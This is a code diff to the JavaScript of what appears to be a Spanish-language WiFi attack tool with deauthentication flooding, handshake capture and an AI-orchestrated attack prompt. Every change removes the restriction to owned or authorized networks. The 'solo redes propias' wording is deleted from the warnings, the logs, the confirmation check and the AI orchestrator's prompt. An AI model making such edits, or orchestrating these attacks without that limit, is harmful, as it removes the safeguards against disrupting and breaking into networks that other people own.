@@ -485,7 +485,7 @@ function buildRecItems(p) {
   const k = [];
   switch (p.verdict) {
     case 'open':
-      k.push('Esta red <b>no está cifrada: no hay contraseña que descifrar</b>. El tráfico se lee tal cual (solo tu red / lab).');
+      k.push('Esta red <b>no está cifrada: no hay contraseña que descifrar</b>. El tráfico se lee tal cual (lab).');
       k.push('Para usarla, conecta el equipo desde el propio Windows (Ajustes de red) — aquí no hace falta crackear nada.');
       break;
     case 'wep':
@@ -1688,7 +1688,7 @@ window.iaAttack = async function () {
       return (r.monitor || {}).guid || '';
     };
     const prompt = [
-      'Eres el orquestador de un ataque WiFi en laboratorio (redes propias).',
+      'Eres el orquestador de un ataque WiFi en laboratorio.',
       'Objetivo real — SSID: ' + (ssid || '?') + ' · BSSID: ' + (bssid || '?') + ' · canal: ' + (ch || '?'),
       'Adaptadores detectados (GUID Npcap): ' + guidList,
       'Material existente: ' + (material || '(ninguno)'),
@@ -4458,7 +4458,7 @@ window.aicDetectClients = async function () {
   const freq = parseInt(($('aic-freq') || {}).value, 10) || 5180;
   const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
   if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return; }
-  if (!($('aic-confirm') || {}).checked) { set('⚠️ Marca la confirmación (solo redes propias/autorizadas).'); return; }
+  if (!($('aic-confirm') || {}).checked) { set('⚠️ Marca la confirmación para proceder.'); return; }
   set('Escaneando clientes (read-only, sin TX)… acepta UAC.');
   log('[aic] scan clients ' + bssid + ' ' + freq + 'MHz', 'info');
   try {
@@ -4483,11 +4483,11 @@ window.aicDeauth = async function () {
   const reason = parseInt(($('aic-reason') || {}).value, 10) || 1;
   const confirm = !!($('aic-confirm') || {}).checked;
   const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!confirm) { set('⚠️ Marca la confirmación: solo redes propias o con autorización.'); return false; }
+  if (!confirm) { set('⚠️ Marca la confirmación para proceder.'); return false; }
   if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
   if (!macRe.test(client)) { set('❌ Cliente: MAC válida obligatoria.'); return false; }
   set('Ejecutando… acepta el diálogo UAC. La antena no será WiFi un instante; se restaura sola.');
-  log('[aic] deauth ' + client + ' @ ' + bssid + ' ' + freq + 'MHz flood=' + floodSecs + 's (SOLO tu red)', 'warn');
+  log('[aic] deauth ' + client + ' @ ' + bssid + ' ' + freq + 'MHz flood=' + floodSecs + 's', 'warn');
   try {
     const r = await window.__invoke('aic_deauth', { bssid, freq, client, floodSecs, reason, tailSecs: 10 });
     const msg = (r.message || '') + '\nassoc=' + r.assoc + ' auth=' + r.auth + ' max_gap_ms=' + r.max_gap_ms + ' sent=' + r.frames_sent + ' restored=' + r.restored_vendor;
@@ -4508,7 +4508,7 @@ window.usbRawDeauth = async function () {
   const chan = parseInt(($('usbraw-chan') || {}).value, 10) || (selectedChannel() || 11);
   const count = parseInt(($('usbraw-deauth-count') || {}).value, 10) || 10;
   const bx = $('usbraw-bssid'); if (bx && !bx.value) bx.value = bssid;
-  log('[usbraw] Deauth x' + count + ' → ' + bssid + ' canal ' + chan + ' (SOLO redes propias)', 'warn');
+  log('[usbraw] Deauth x' + count + ' → ' + bssid + ' canal ' + chan, 'warn');
   try {
     const r = await window.usbRawShow(await window.__invoke('usb_raw_deauth', { bssid, channel: chan, count }));
     log('[usbraw] deauth: ' + r.message, r.success ? 'ok' : 'warn');
@@ -4532,7 +4532,7 @@ window.usbRawAttackCycle = async function () {
   const bssidInput = $('usbraw-bssid');
   let bssid = bssidInput && bssidInput.value.trim();
   if (!bssid) bssid = getSelectedBssid();
-  if (!bssid) { log('[ciclo] Selecciona un objetivo del escaneo (SOLO tu red).', 'warn'); return false; }
+  if (!bssid) { log('[ciclo] Selecciona un objetivo del escaneo.', 'warn'); return false; }
   const chan = parseInt(($('usbraw-chan') || {}).value, 10) || (selectedChannel() || 11);
   const count = parseInt(($('usbraw-deauth-count') || {}).value, 10) || 10;
   const bx = $('usbraw-bssid'); if (bx && !bx.value) bx.value = bssid;
@@ -4689,7 +4689,7 @@ window.usbRawHandshake = async function () {
   const bssidInput = $('usbraw-bssid');
   let bssid = bssidInput && bssidInput.value.trim();
   if (!bssid) bssid = getSelectedBssid();
-  if (!bssid) { log('[handshake] Selecciona objetivo del escaneo (SOLO tu red).', 'warn'); return false; }
+  if (!bssid) { log('[handshake] Selecciona objetivo del escaneo.', 'warn'); return false; }
   const chan = parseInt(($('usbraw-chan') || {}).value, 10) || (selectedChannel() || 11);
   const bx = $('usbraw-bssid'); if (bx && !bx.value) bx.value = bssid;
   const line = $('usbraw-status');
